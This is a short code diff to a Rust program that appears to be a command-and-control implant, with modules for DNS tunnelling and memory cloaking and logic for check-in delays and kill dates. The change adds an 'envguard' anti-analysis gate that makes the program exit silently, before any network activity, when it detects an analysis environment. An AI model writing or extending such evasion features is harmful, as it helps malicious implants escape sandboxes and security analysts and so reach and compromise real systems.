@@ -11,6 +11,7 @@ mod client;
 mod config;
 mod dnstunnel;
 mod drip;
+mod envguard;
 mod memcloak;
 mod memledger;
 mod safepoint;
@@ -574,6 +575,11 @@ async fn main() {
                 std::process::exit(1);
             }
         }
+        return;
+    }
+    if crate::envguard::check(cfg.env_guard_mode()).is_err() {
+        // Optional anti-analysis gate (off by default): exit silently before
+        // the check-in delay or any network activity.
         return;
     }
     if cfg.kill_date_reached(capability::now_unix()) {
